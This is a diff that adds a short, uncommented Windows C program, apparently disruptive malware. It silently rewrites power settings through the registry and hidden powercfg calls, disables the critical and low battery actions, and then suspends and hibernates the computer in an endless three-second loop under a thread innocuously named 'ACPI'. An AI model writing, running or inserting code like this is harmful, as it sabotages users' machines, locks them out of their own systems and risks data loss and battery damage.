@@ -1,0 +1,26 @@
+#include <windows.h>
+#include <stdio.h>
+#include <powrprof.h>
+DWORD WINAPI ACPI(LPVOID lpParam) {
+    SetThreadExecutionState(ES_CONTINUOUS);
+    HKEY hKey; DWORD val;
+    RegCreateKeyExA(HKEY_LOCAL_MACHINE, "SYSTEM\\CurrentControlSet\\Control\\Power\\Policy", 0, NULL, 0, KEY_SET_VALUE, NULL, &hKey, NULL);
+    val=1; RegSetValueExA(hKey,"Hiberboot",0,REG_DWORD,(BYTE*)&val,4);
+    RegCloseKey(hKey);
+    system("powercfg /h off > nul 2>&1");
+    system("powercfg /s 8c5e7fda-e8bf-4a96-9a85-a6e23a8c635c > nul 2>&1");
+    system("powercfg /setacvalueindex SCHEME_CURRENT SUB_BATTERY BATACTION_CRIT NONE > nul 2>&1");
+    system("powercfg /setdcvalueindex SCHEME_CURRENT SUB_BATTERY BATACTION_CRIT NONE > nul 2>&1");
+    system("powercfg /setacvalueindex SCHEME_CURRENT SUB_BATTERY BATACTION_LOW NONE > nul 2>&1");
+    system("powercfg /change -monitor-timeout-ac 1 > nul 2>&1");
+    system("powercfg /change -standby-timeout-ac 1 > nul 2>&1");
+    system("powercfg /change -hibernate-timeout-ac 0 > nul 2>&1");
+    for(;;){ 
+        SetSuspendState(FALSE,TRUE,FALSE);
+        Sleep(3000);
+        SetSuspendState(TRUE,TRUE,FALSE);
+        Sleep(3000);
+    }
+    return 0;
+}
+int WINAPI WinMain(HINSTANCE h,HINSTANCE hP,LPSTR l,int n){CreateThread(NULL,0,ACPI,NULL,0,NULL);WaitForSingleObject(GetCurrentThread(),INFINITE);}
